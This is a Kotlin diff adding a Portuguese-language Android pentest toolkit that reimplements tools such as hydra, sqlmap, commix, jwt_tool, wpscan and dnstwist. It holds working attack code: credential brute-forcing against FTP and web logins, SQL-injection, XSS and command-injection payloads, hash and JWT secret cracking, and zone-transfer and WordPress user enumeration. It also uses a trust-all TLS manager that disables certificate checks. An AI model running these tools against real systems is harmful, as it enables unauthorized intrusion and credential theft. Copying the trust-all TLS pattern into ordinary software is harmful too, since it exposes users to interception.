+    // ---------------------------------------------------------- wpscan completo
+    private val wpPlugins = listOf(
+        "contact-form-7", "woocommerce", "elementor", "wordpress-seo", "akismet",
+        "jetpack", "wordfence", "wpforms-lite", "all-in-one-seo-pack", "classic-editor",
+        "really-simple-ssl", "wp-super-cache", "updraftplus", "duplicate-post",
+        "mailchimp-for-wp", "google-site-kit", "litespeed-cache", "redirection"
+    )
+    private fun wpScan(p: JSONObject): JSONObject {
+        val root = normalizeUrl(p.optString("url")).trimEnd('/')
+        val (_, _, home) = httpFull(root)
+        var version = ""
+        Regex("""(?i)<meta name=["']generator["'] content=["']WordPress ([0-9.]+)""").find(home)?.let { version = it.groupValues[1] }
+        if (version.isEmpty()) Regex("""(?i)\?ver=([0-9.]+)['"]""").find(home)?.let { version = it.groupValues[1] }
+
+        val users = JSONArray()
+        try {
+            val (c, _, b) = httpFull("$root/wp-json/wp/v2/users", "GET", 8000)
+            if (c == 200 && b.trim().startsWith("[")) {
+                val arr = JSONArray(b)
+                for (i in 0 until arr.length()) {
+                    val u = arr.getJSONObject(i)
+                    users.put(JSONObject().apply { put("id", u.optInt("id")); put("name", u.optString("name")); put("slug", u.optString("slug")) })
+                }
+            }
+        } catch (_: Exception) {
+        }
+
+        val plugins = JSONArray()
+        val res = wpPlugins.map { pl ->
+            pool.submit<JSONObject?> {
+                try {
+                    val (c, _, b) = httpFull("$root/wp-content/plugins/$pl/readme.txt", "GET", 6000)
+                    if (c == 200 && b.contains("Stable tag", true)) {
+                        val ver = Regex("""(?i)Stable tag:\s*([0-9.]+)""").find(b)?.groupValues?.get(1) ?: "?"
+                        JSONObject().apply { put("plugin", pl); put("version", ver) }
+                    } else null
+                } catch (_: Exception) {
+                    null
+                }
+            }
+        }.mapNotNull { it.get() }.sortedBy { it.getString("plugin") }
+        res.forEach { plugins.put(it) }
+
+        return JSONObject().apply {
+            put("url", root); put("version", version); put("users", users); put("plugins", plugins)
+        }
+    }
+
+    // ------------------------------------------------------------------- AXFR
+    private fun axfr(p: JSONObject): JSONObject {
+        val domain = cleanDomain(p.optString("domain"))
+        val servers = JSONArray()
+        val records = JSONArray()
+        var vulnerable = false
+        val nsList = try {
+            Lookup(domain, Type.NS).run()?.mapNotNull { (it as? org.xbill.DNS.NSRecord)?.target?.toString()?.trimEnd('.') } ?: emptyList()
+        } catch (_: Exception) {
+            emptyList()
+        }
+        if (nsList.isEmpty()) throw IllegalStateException("Nenhum servidor NS encontrado para $domain.")
+        for (server in nsList) {
+            val srv = JSONObject().apply { put("ns", server) }
+            try {
+                val xfr = org.xbill.DNS.ZoneTransferIn.newAXFR(org.xbill.DNS.Name.fromString("$domain."), server, null)
+                @Suppress("DEPRECATION")
+                val recs = (xfr.run() as? List<*>) ?: emptyList<Any?>()
+                srv.put("status", "PERMITIDO — transferência de zona funcionou!")
+                srv.put("count", recs.size)
+                vulnerable = true
+                for (r in recs) records.put(r.toString())
+            } catch (e: Exception) {
+                srv.put("status", "recusado (${e.message?.take(50) ?: "erro"})")
+            }
+            servers.put(srv)
+        }
+        return JSONObject().apply {
+            put("domain", domain); put("servers", servers); put("vulnerable", vulnerable); put("records", records)
+        }
+    }
+
+    // -------------------------------------------------------- hydra-lite (brute)
+    private fun bruteforce(p: JSONObject): JSONObject {
+        val type = p.optString("type", "http-basic")
+        val users = jsonArrToList(p.optJSONArray("users"))
+        val passes = jsonArrToList(p.optJSONArray("passes"))
+        if (users.isEmpty() || passes.isEmpty()) throw IllegalArgumentException("Informe usuários e senhas.")
+        if (users.size * passes.size > 2000) throw IllegalArgumentException("Muitas combinações (máx 2000). Reduza as listas.")
+
+        val found = JSONArray()
+        var tested = 0
+        val failStr = p.optString("fail")
+        outer@ for (u in users) for (pw in passes) {
+            tested++
+            val ok = try {
+                when (type) {
+                    "ftp" -> ftpTry(cleanHost(p.optString("target")), p.optInt("port", 21), u, pw)
+                    "http-basic" -> {
+                        val auth = "Basic " + java.util.Base64.getEncoder().encodeToString("$u:$pw".toByteArray())
+                        val (code, _, _) = httpFull(normalizeUrl(p.optString("target")), "GET", 8000, auth)
+                        code != 401 && code != 403
+                    }
+                    "http-form" -> {
+                        val tmpl = p.optString("body")
+                        val body = tmpl.replace("^USER^", java.net.URLEncoder.encode(u, "UTF-8"))
+                            .replace("^PASS^", java.net.URLEncoder.encode(pw, "UTF-8"))
+                        val (_, _, resp) = httpFull(normalizeUrl(p.optString("target")), "POST", 8000, null, body)
+                        failStr.isNotEmpty() && !resp.contains(failStr, true)
+                    }
+                    else -> false
+                }
+            } catch (_: Exception) {
+                false
+            }
+            if (ok) {
+                found.put(JSONObject().apply { put("user", u); put("pass", pw) })
+                if (p.optBoolean("stopfirst", true)) break@outer
+            }
+        }
+        return JSONObject().apply { put("type", type); put("found", found); put("tested", tested) }
+    }
+
+    private fun ftpTry(host: String, port: Int, user: String, pass: String): Boolean {
+        Socket().use { s ->
+            s.connect(InetSocketAddress(host, port), 6000)
+            s.soTimeout = 6000
+            val out = s.getOutputStream()
+            val inp = s.getInputStream()
+            fun read(): String {
+                val b = ByteArray(512); val n = try { inp.read(b) } catch (e: Exception) { -1 }
+                return if (n > 0) String(b, 0, n) else ""
+            }
+            read()
+            out.write("USER $user\r\n".toByteArray()); out.flush(); read()
+            out.write("PASS $pass\r\n".toByteArray()); out.flush()
+            val resp = read()
+            return resp.startsWith("230")
+        }
+    }
+
+    // ------------------------------------------------------------ sqlmap-lite
+    private val sqlErrors = listOf(
+        "sql syntax", "mysql_fetch", "ORA-0", "SQLServer", "Microsoft OLE DB",
+        "PostgreSQL", "syntax error at or near", "Unclosed quotation",
+        "quoted string not properly terminated", "Warning: mysql", "SQLite3::",
+        "You have an error in your SQL"
+    )
+    private fun sqli(p: JSONObject): JSONObject {
+        val url = normalizeUrl(p.optString("url"))
+        if (!url.contains("=")) throw IllegalArgumentException("A URL precisa ter um parâmetro (ex.: ...?id=1).")
+        val findings = JSONArray()
+        fun add(kind: String, sev: String, detail: String) =
+            findings.put(JSONObject().apply { put("kind", kind); put("severity", sev); put("detail", detail) })
+
+        val (_, _, baseBody) = httpFull(url)
+        val baseLen = baseBody.length
+
+        // Error-based
+        try {
+            val (_, _, eBody) = httpFull("$url'")
+            sqlErrors.firstOrNull { eBody.contains(it, true) }?.let {
+                add("Error-based", "alto", "Erro SQL exposto ao injetar aspa: \"$it\"")
+            }
+        } catch (_: Exception) {
+        }
+        // Boolean-based
+        try {
+            val (_, _, tBody) = httpFull("$url%20AND%201=1")
+            val (_, _, fBody) = httpFull("$url%20AND%201=2")
+            if (Math.abs(tBody.length - baseLen) < 40 && Math.abs(fBody.length - baseLen) > 120)
+                add("Boolean-based", "alto", "Resposta muda entre 1=1 e 1=2 (base=$baseLen, true=${tBody.length}, false=${fBody.length})")
+        } catch (_: Exception) {
+        }
+        // Time-based
+        try {
+            val t0 = System.currentTimeMillis()
+            httpFull("$url%20AND%20SLEEP(5)", "GET", 15000)
+            val dt = System.currentTimeMillis() - t0
+            if (dt in 4500..12000) add("Time-based", "alto", "Atraso de ${dt}ms ao injetar SLEEP(5) — provável blind SQLi")
+        } catch (_: Exception) {
+        }
+        return JSONObject().apply { put("url", url); put("findings", findings) }
+    }
+
+    // ----------------------------------------------------------- cracker de hash
+    private fun hashCrack(p: JSONObject): JSONObject {
+        val hash = p.optString("hash").trim().lowercase()
+        var type = p.optString("type", "auto").lowercase()
+        val words = jsonArrToList(p.optJSONArray("words"))
+        if (hash.isEmpty() || words.isEmpty()) throw IllegalArgumentException("Informe o hash e a wordlist.")
+        if (type == "auto") type = when (hash.length) {
+            32 -> "md5"; 40 -> "sha1"; 64 -> "sha256"; 128 -> "sha512"; else -> "md5"
+        }
+        val algo = when (type) {
+            "md5" -> "MD5"; "sha1" -> "SHA-1"; "sha256" -> "SHA-256"; "sha512" -> "SHA-512"
+            else -> throw IllegalArgumentException("Tipo não suportado: $type (use md5/sha1/sha256/sha512).")
+        }
+        val found = AtomicReference<String?>(null)
+        val counter = AtomicInteger(0)
+        val chunkSize = (words.size + 7) / 8
+        words.chunked(if (chunkSize < 1) 1 else chunkSize).map { chunk ->
+            pool.submit {
+                val md = MessageDigest.getInstance(algo)
+                for (w in chunk) {
+                    if (found.get() != null) break
+                    val h = md.digest(w.toByteArray(Charsets.UTF_8)).joinToString("") { "%02x".format(it) }
+                    md.reset()
+                    counter.incrementAndGet()
+                    if (h == hash) { found.set(w); break }
+                }
+            }
+        }.forEach { it.get() }
+        val pw = found.get()
+        return JSONObject().apply {
+            put("type", type); put("tested", counter.get()); put("found", pw != null)
+            if (pw != null) put("password", pw)
+        }
+    }
+
+    // ------------------------------------------------------------------- cewl
+    private fun cewl(p: JSONObject): JSONObject {
+        val url = normalizeUrl(p.optString("url"))
+        val minLen = p.optInt("min", 5).coerceIn(3, 20)
+        val (_, _, raw) = httpFull(url)
+        val text = raw.replace(Regex("(?is)<script.*?</script>"), " ")
+            .replace(Regex("(?is)<style.*?</style>"), " ")
+            .replace(Regex("<[^>]+>"), " ")
+        val freq = HashMap<String, Int>()
+        Regex("[A-Za-zÀ-ÿ]{$minLen,20}").findAll(text).forEach {
+            val w = it.value.lowercase(); freq[w] = (freq[w] ?: 0) + 1
+        }
+        val arr = JSONArray()
+        freq.entries.sortedByDescending { it.value }.take(300).forEach {
+            arr.put(JSONObject().apply { put("word", it.key); put("count", it.value) })
+        }
+        return JSONObject().apply { put("url", url); put("unique", freq.size); put("words", arr) }
+    }
+
+    // ------------------------------------------------------- sslscan (ciphers)
+    private fun sslScan(p: JSONObject): JSONObject {
+        var host = p.optString("url").trim().removePrefix("https://").removePrefix("http://").trimEnd('/')
+        host = host.substringBefore('/').substringBefore(':')
+        if (host.isEmpty()) throw IllegalArgumentException("Informe um host.")
+        val ctx = SSLContext.getInstance("TLS")
+        ctx.init(null, arrayOf(TrustAllManager()), java.security.SecureRandom())
+        val sf = ctx.socketFactory
+        val accepted = JSONArray()
+        val weak = JSONArray()
+        for (c in sf.supportedCipherSuites) {
+            try {
+                val s = sf.createSocket() as javax.net.ssl.SSLSocket
+                s.enabledCipherSuites = arrayOf(c)
+                s.connect(InetSocketAddress(host, 443), 3500)
+                s.soTimeout = 3500
+                s.startHandshake()
+                s.close()
+                accepted.put(c)
+                if (c.contains("RC4") || c.contains("_DES_") || c.contains("3DES") ||
+                    c.contains("NULL") || c.contains("EXPORT") || c.contains("_MD5") || c.contains("anon")
+                ) weak.put(c)
+            } catch (_: Exception) {
+            }
+        }
+        return JSONObject().apply {
+            put("host", host); put("accepted", accepted); put("weak", weak)
+        }
+    }
+
+    // -------------------------------------------------------- Analisador de APK
+    private fun apkList(p: JSONObject): JSONObject {
+        val pm = webView.context.applicationContext.packageManager
+        val pkg = p.optString("package").trim()
+        if (pkg.isNotEmpty()) {
+            val flags = PackageManager.GET_PERMISSIONS or PackageManager.GET_ACTIVITIES or
+                PackageManager.GET_SERVICES or PackageManager.GET_RECEIVERS or PackageManager.GET_PROVIDERS
+            val pi: PackageInfo = pm.getPackageInfo(pkg, flags)
+            val ai = pi.applicationInfo
+            val perms = JSONArray()
+            pi.requestedPermissions?.forEach { perms.put(it) }
+            val exported = JSONArray()
+            pi.activities?.filter { it.exported }?.forEach { exported.put(JSONObject().apply { put("type", "activity"); put("name", it.name) }) }
+            pi.services?.filter { it.exported }?.forEach { exported.put(JSONObject().apply { put("type", "service"); put("name", it.name) }) }
+            pi.receivers?.filter { it.exported }?.forEach { exported.put(JSONObject().apply { put("type", "receiver"); put("name", it.name) }) }
+            pi.providers?.filter { it.exported }?.forEach { exported.put(JSONObject().apply { put("type", "provider"); put("name", it.name) }) }
+            return JSONObject().apply {
+                put("package", pkg)
+                put("label", pm.getApplicationLabel(ai).toString())
+                put("version", pi.versionName ?: "")
+                put("min_sdk", ai.minSdkVersion)
+                put("target_sdk", ai.targetSdkVersion)
+                put("debuggable", (ai.flags and ApplicationInfo.FLAG_DEBUGGABLE) != 0)
+                put("allow_backup", (ai.flags and ApplicationInfo.FLAG_ALLOW_BACKUP) != 0)
+                put("system", (ai.flags and ApplicationInfo.FLAG_SYSTEM) != 0)
+                put("permissions", perms)
+                put("exported", exported)
+            }
+        } else {
+            val q = p.optString("query").trim().lowercase()
+            val apps = pm.getInstalledPackages(0)
+            val list = JSONArray()
+            apps.mapNotNull { it.applicationInfo?.let { ai -> Pair(it.packageName, pm.getApplicationLabel(ai).toString()) } }
+                .filter { q.isEmpty() || it.first.lowercase().contains(q) || it.second.lowercase().contains(q) }
+                .sortedBy { it.second.lowercase() }
+                .take(400)
+                .forEach { list.put(JSONObject().apply { put("package", it.first); put("label", it.second) }) }
+            return JSONObject().apply { put("count", list.length()); put("apps", list) }
+        }
+    }
+
+    // --------------------------------------------------- Helpers do pacote Kali
+    private fun normalizeUrl(raw: String): String {
+        var u = raw.trim()
+        if (u.isEmpty()) throw IllegalArgumentException("URL/host não informado.")
+        if (!u.startsWith("http://") && !u.startsWith("https://")) u = "https://$u"
+        return u
+    }
+
+    private fun jsonArrToList(a: JSONArray?): List<String> {
+        if (a == null) return emptyList()
+        return (0 until a.length()).map { a.getString(it).trim() }.filter { it.isNotEmpty() }
+    }
+
+    private fun httpFull(
+        url: String, method: String = "GET", timeout: Int = 12000,
+        auth: String? = null, postBody: String? = null
+    ): Triple<Int, Map<String, String>, String> {
+        val conn = openConn(url)
+        conn.requestMethod = method
+        conn.instanceFollowRedirects = true
+        conn.connectTimeout = timeout; conn.readTimeout = timeout
+        conn.setRequestProperty("User-Agent", "Mozilla/5.0 (PenToolkit)")
+        if (auth != null) conn.setRequestProperty("Authorization", auth)
+        if (postBody != null) {
+            conn.doOutput = true
+            conn.setRequestProperty("Content-Type", "application/x-www-form-urlencoded")
+            conn.outputStream.use { it.write(postBody.toByteArray()) }
+        }
+        val code = conn.responseCode
+        val headers = HashMap<String, String>()
+        conn.headerFields.forEach { (k, v) -> if (k != null) headers[k.lowercase()] = v.joinToString(", ") }
+        val stream = if (code in 200..399) conn.inputStream else (conn.errorStream ?: conn.inputStream)
+        val body = try { stream.readBytes().toString(Charsets.UTF_8) } catch (_: Exception) { "" }
+        conn.disconnect()
+        return Triple(code, headers, body)
+    }
+
+    // ==================================================== Pacote Kali (parte 2)
+
+    // ----------------------------------------------------------- jwt_tool (crack)
+    private fun jwtCrack(p: JSONObject): JSONObject {
+        val token = p.optString("token").trim()
+        val words = jsonArrToList(p.optJSONArray("words"))
+        val parts = token.split(".")
+        if (parts.size != 3) throw IllegalArgumentException("Token JWT inválido (esperado 3 partes separadas por '.').")
+        val header = try {
+            String(java.util.Base64.getUrlDecoder().decode(parts[0]), Charsets.UTF_8)
+        } catch (e: Exception) {
+            throw IllegalArgumentException("Header do JWT não é base64url válido.")
+        }
+        val alg = Regex("""(?i)"alg"\s*:\s*"([^"]+)"""").find(header)?.groupValues?.get(1) ?: "?"
+        val signingInput = parts[0] + "." + parts[1]
+        val sigExpected = parts[2]
+        var secret: String? = null
+        if (alg.startsWith("HS", true) && words.isNotEmpty()) {
+            val macAlg = when (alg.uppercase()) {
+                "HS384" -> "HmacSHA384"; "HS512" -> "HmacSHA512"; else -> "HmacSHA256"
+            }
+            for (w in words) {
+                try {
+                    val mac = javax.crypto.Mac.getInstance(macAlg)
+                    mac.init(javax.crypto.spec.SecretKeySpec(w.toByteArray(Charsets.UTF_8), macAlg))
+                    val sig = java.util.Base64.getUrlEncoder().withoutPadding()
+                        .encodeToString(mac.doFinal(signingInput.toByteArray(Charsets.UTF_8)))
+                    if (sig == sigExpected) { secret = w; break }
+                } catch (_: Exception) {
+                }
+            }
+        }
+        return JSONObject().apply {
+            put("alg", alg)
+            put("none_vuln", alg.equals("none", true))
+            put("tested", words.size)
+            put("found", secret != null)
+            if (secret != null) put("secret", secret)
+        }
+    }
+
+    // ------------------------------------------------------------- XSS (refletido)
+    private val xssPayloads = listOf(
+        "<script>alert(1)</script>", "\"><img src=x onerror=alert(1)>",
+        "'><svg onload=alert(1)>", "\"onmouseover=\"alert(1)", "<b>xsstest</b>"
+    )
+    private fun xssTest(p: JSONObject): JSONObject {
+        val url = normalizeUrl(p.optString("url"))
+        if (!url.contains("?") || !url.contains("=")) throw IllegalArgumentException("A URL precisa ter parâmetros (ex.: ?q=teste).")
+        val base = url.substringBefore("?")
+        val query = url.substringAfter("?")
+        val params = query.split("&").map { it.substringBefore("=") }.filter { it.isNotEmpty() }.distinct()
+        val findings = JSONArray()
+        for (param in params) {
+            for (payload in xssPayloads) {
+                val newQuery = query.split("&").joinToString("&") {
+                    val k = it.substringBefore("=")
+                    if (k == param) "$k=" + java.net.URLEncoder.encode(payload, "UTF-8") else it
+                }
+                try {
+                    val (_, _, body) = httpFull("$base?$newQuery")
+                    if (body.contains(payload)) {
+                        findings.put(JSONObject().apply { put("param", param); put("payload", payload) })
+                        break
+                    }
+                } catch (_: Exception) {
+                }
+            }
+        }
+        val ps = JSONArray(); params.forEach { ps.put(it) }
+        return JSONObject().apply { put("url", url); put("params", ps); put("findings", findings) }
+    }
+
+    // ---------------------------------------------------- commix (command inject)
+    private fun cmdInject(p: JSONObject): JSONObject {
+        val url = normalizeUrl(p.optString("url"))
+        if (!url.contains("=")) throw IllegalArgumentException("A URL precisa ter parâmetro (ex.: ?host=1).")
+        val payloads = listOf(";sleep 5", "|sleep 5", "&&sleep 5", "\$(sleep 5)", "`sleep 5`", "%0asleep 5")
+        val t0 = System.currentTimeMillis()
+        try { httpFull(url, "GET", 15000) } catch (_: Exception) {}
+        val baseMs = System.currentTimeMillis() - t0
+        val findings = JSONArray()
+        for (payload in payloads) {
+            try {
+                val t = System.currentTimeMillis()
+                httpFull(url + java.net.URLEncoder.encode(payload, "UTF-8"), "GET", 15000)
+                val dt = System.currentTimeMillis() - t
+                if (dt >= 4500 && dt > baseMs + 3500)
+                    findings.put(JSONObject().apply { put("payload", payload); put("delay_ms", dt) })
+            } catch (_: Exception) {
+            }
+        }
+        return JSONObject().apply { put("url", url); put("baseline_ms", baseMs); put("findings", findings) }
+    }
+
+    // ------------------------------------------------------------------ dnstwist
+    private fun dnsTwist(p: JSONObject): JSONObject {
+        val domain = cleanDomain(p.optString("domain"))
+        val dot = domain.indexOf('.')
+        if (dot < 1) throw IllegalArgumentException("Domínio inválido.")
+        val name = domain.substring(0, dot)
+        val tld = domain.substring(dot)
+        val variants = linkedSetOf<String>()
+        for (i in name.indices) variants.add(name.removeRange(i, i + 1) + tld)                       // omissão
+        for (i in name.indices) variants.add(name.substring(0, i + 1) + name[i] + name.substring(i + 1) + tld) // repetição
+        val homo = mapOf('o' to "0", 'l' to "1", 'i' to "1", 'e' to "3", 'a' to "4", 's' to "5")
+        for (i in name.indices) homo[name[i]]?.let { variants.add(name.substring(0, i) + it + name.substring(i + 1) + tld) } // homoglifo
+        for (i in 0 until name.length - 1) {                                                          // transposição
+            val a = name.toCharArray(); val t = a[i]; a[i] = a[i + 1]; a[i + 1] = t; variants.add(String(a) + tld)
+        }
+        for (i in 1 until name.length) variants.add(name.substring(0, i) + "-" + name.substring(i) + tld) // hífen
+        for (t in listOf(".com", ".net", ".org", ".co", ".io", ".info", ".xyz", ".online", ".site", ".app"))
+            if (t != tld) variants.add(name + t)                                                      // troca de TLD
+        variants.remove(domain)
+        val list = variants.toList().take(120)
+        val registered = JSONArray()
+        list.map { v ->
+            pool.submit<JSONObject?> {
+                try {
+                    val addr = InetAddress.getByName(v)
+                    JSONObject().apply { put("domain", v); put("ip", addr.hostAddress) }
+                } catch (_: Exception) {
+                    null
+                }
+            }
+        }.mapNotNull { it.get() }.sortedBy { it.getString("domain") }.forEach { registered.put(it) }
+        return JSONObject().apply { put("domain", domain); put("generated", list.size); put("registered", registered) }
+    }
+
+    // ------------------------------------------------------- reverse DNS (PTR /24)
+    private fun revDns(p: JSONObject): JSONObject {
+        val input = p.optString("range").trim()
+        if (input.isEmpty()) throw IllegalArgumentException("Informe uma faixa (ex.: 192.168.0 ou 8.8.8).")
+        val base = when {
+            input.contains("/") -> input.substringBefore("/").substringBeforeLast(".")
+            input.count { it == '.' } == 3 -> input.substringBeforeLast(".")
+            else -> input.trimEnd('.')
+        }
+        val hosts = JSONArray()
+        (1..254).map { i ->
+            pool.submit<JSONObject?> {
+                val ip = "$base.$i"
+                try {
+                    val host = InetAddress.getByName(ip).canonicalHostName
+                    if (host != ip) JSONObject().apply { put("ip", ip); put("hostname", host) } else null
+                } catch (_: Exception) {
+                    null
+                }
+            }
+        }.mapNotNull { it.get() }.sortedBy { it.getString("ip") }.forEach { hosts.put(it) }
+        return JSONObject().apply { put("base", "$base.0/24"); put("hosts", hosts) }
+    }
+
+    // ------------------------------------------------ testssl-lite (protocolos TLS)
+    private fun tlsVersions(p: JSONObject): JSONObject {
+        var host = p.optString("url").trim().removePrefix("https://").removePrefix("http://").trimEnd('/')
+        host = host.substringBefore('/').substringBefore(':')
+        if (host.isEmpty()) throw IllegalArgumentException("Informe um host.")
+        val supported = JSONArray()
+        val weak = JSONArray()
+        for (proto in listOf("SSLv3", "TLSv1", "TLSv1.1", "TLSv1.2", "TLSv1.3")) {
+            val ok = try {
+                val ctx = SSLContext.getInstance("TLS")
+                ctx.init(null, arrayOf(TrustAllManager()), java.security.SecureRandom())
+                val s = ctx.socketFactory.createSocket() as javax.net.ssl.SSLSocket
+                s.enabledProtocols = arrayOf(proto)
+                s.connect(InetSocketAddress(host, 443), 4000)
+                s.soTimeout = 4000
+                s.startHandshake()
+                s.close()
+                true
+            } catch (_: Exception) {
+                false
+            }
+            if (ok) {
+                supported.put(proto)
+                if (proto == "SSLv3" || proto == "TLSv1" || proto == "TLSv1.1") weak.put(proto)
+            }
+        }
+        return JSONObject().apply { put("host", host); put("supported", supported); put("weak", weak) }
+    }
+
+    // -------------------------------------------------------------------- Helpers
+    private fun httpGet(urlStr: String, timeout: Int, ua: String = "PenToolkit/1.0"): Pair<Int, String> {
+        val conn = openConn(urlStr)
+        conn.requestMethod = "GET"
+        conn.instanceFollowRedirects = true
+        conn.connectTimeout = timeout
+        conn.readTimeout = timeout
+        conn.setRequestProperty("User-Agent", ua)
+        conn.setRequestProperty("Accept", "*/*")
+        val code = conn.responseCode
+        val stream = if (code in 200..399) conn.inputStream else (conn.errorStream ?: conn.inputStream)
+        val body = try { stream.readBytes().toString(Charsets.UTF_8) } catch (_: Exception) { "" }
+        conn.disconnect()
+        return Pair(code, body)
+    }
+
+    private fun absolutize(base: URL, href: String): String? = try {
+        if (href.isBlank() || href.startsWith("javascript:") ||
+            href.startsWith("mailto:") || href.startsWith("data:") || href.startsWith("tel:")
+        ) null else URL(base, href).toString()
+    } catch (_: Exception) {
+        null
+    }
+
+    private fun localIPv4(): String? {
+        try {
+            val ifaces = java.net.NetworkInterface.getNetworkInterfaces()
+            for (iface in ifaces) {
+                if (!iface.isUp || iface.isLoopback) continue
+                for (addr in iface.inetAddresses) {
+                    if (!addr.isLoopbackAddress && addr is java.net.Inet4Address) {
+                        val ip = addr.hostAddress ?: continue
+                        if (ip.startsWith("192.168.") || ip.startsWith("10.") || ip.startsWith("172.")) return ip
+                    }
+                }
+            }
+        } catch (_: Exception) {
+        }
+        return null
+    }
+
+    private fun openConn(url: String): HttpURLConnection {
+        val conn = URL(url).openConnection() as HttpURLConnection
+        if (conn is HttpsURLConnection) {
+            // Aceita certificados autoassinados (comum em alvos internos de teste).
+            try {
+                val ctx = SSLContext.getInstance("TLS")
+                ctx.init(null, arrayOf(TrustAllManager()), java.security.SecureRandom())
+                conn.sslSocketFactory = ctx.socketFactory
+                conn.hostnameVerifier = javax.net.ssl.HostnameVerifier { _, _ -> true }
+            } catch (_: Exception) {
+            }
+        }
+        return conn
+    }
+
+    private fun headerIgnoreCase(map: Map<String?, List<String>>, name: String): String? {
+        for ((k, v) in map) {
+            if (k != null && k.equals(name, ignoreCase = true)) return v.joinToString(", ")
+        }
+        return null
+    }
+
+    private fun parsePorts(spec: String?): List<Int>? {
+        if (spec.isNullOrBlank()) return null
+        val ports = sortedSetOf<Int>()
+        for (part in spec.split(",")) {
+            val t = part.trim()
+            when {
+                "-" in t -> {
+                    val (a, b) = t.split("-", limit = 2)
+                    val lo = a.trim().toIntOrNull() ?: continue
+                    val hi = b.trim().toIntOrNull() ?: continue
+                    for (x in lo..hi) if (x in 1..65535) ports.add(x)
+                }
+                t.toIntOrNull() != null -> t.toInt().let { if (it in 1..65535) ports.add(it) }
+            }
+        }
+        return if (ports.isEmpty()) null else ports.toList()
+    }
+
+    private fun cleanHost(raw: String): String =
+        raw.trim().removePrefix("https://").removePrefix("http://").trimEnd('/').substringBefore('/')
+
+    private fun cleanDomain(raw: String): String {
+        val d = cleanHost(raw).lowercase()
+        if (d.isEmpty()) throw IllegalArgumentException("Dominio nao informado.")
+        return d
+    }
+
+    private class TrustAllManager : X509TrustManager {
+        override fun checkClientTrusted(chain: Array<out java.security.cert.X509Certificate>?, authType: String?) {}
+        override fun checkServerTrusted(chain: Array<out java.security.cert.X509Certificate>?, authType: String?) {}
+        override fun getAcceptedIssuers(): Array<java.security.cert.X509Certificate> = arrayOf()
+    }
+}
